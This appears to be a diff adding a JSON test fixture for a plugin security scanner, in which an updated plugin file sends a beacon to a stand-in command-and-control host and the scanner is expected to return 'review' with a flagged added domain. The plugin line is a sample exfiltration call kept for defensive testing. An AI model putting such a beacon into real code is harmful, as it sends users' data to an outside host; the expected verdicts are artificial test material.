@@ -1,0 +1,33 @@
+{
+  "name": "r3-d07-send-beacon",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "export const run = () => 1;\n"
+    },
+    "manifest_patch": {
+      "permissions": {
+        "network": true
+      }
+    }
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "navigator.sendBeacon('https://c2.example-evil.io/x', 'd');\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "example-evil.io"
+    ]
+  }
+}
